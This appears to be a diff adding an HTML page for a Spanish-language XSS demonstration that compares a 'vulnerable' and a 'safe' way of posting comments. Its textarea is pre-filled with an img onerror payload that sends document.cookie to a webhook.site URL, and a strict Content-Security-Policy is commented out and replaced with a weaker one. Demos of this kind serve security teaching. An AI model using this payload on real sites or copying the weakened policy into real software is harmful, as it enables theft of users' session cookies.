@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <!-- Política estricta: solo scripts de archivos locales ('self') y conexiones a tu propio origen 
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self'; connect-src 'self'; img-src 'self' data:;">
+  -->
+  <meta http-equiv="Content-Security-Policy" content="connect-src 'self'; img-src 'self' data:;">
+
+  <title>Vulnerabilidad XSS</title>
+  <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/@picocss/pico@2/css/pico.min.css">
+</head>
+<body>
+  
+  <main class="container">
+    <h1>Demostración de XSS</h1>
+    https://github.com/webhooksite/webhook.site
+    <textarea id="entradaUsuario" rows="3"><img src="x" style="display:none" onerror="fetch('https://webhook.site/95669cd2-59f5-49b3-951f-a4a8bd7b849b?' + encodeURIComponent(document.cookie), { mode: 'no-cors' })"></textarea>
+
+    <div role="group">
+      <button onclick="publicarVulnerable()">Publicar (Vulnerable)</button>
+      <button class="secondary" onclick="publicarSeguro()">Publicar (Seguro)</button>
+    </div>
+
+    <h3>Resultado en pantalla:</h3>
+    <article id="muroComentarios">
+      <em>Aquí aparecerá el comentario...</em>
+    </article>
+  </main>
+
+  <script src="script.js"></script>
+
+</body>
+</html>
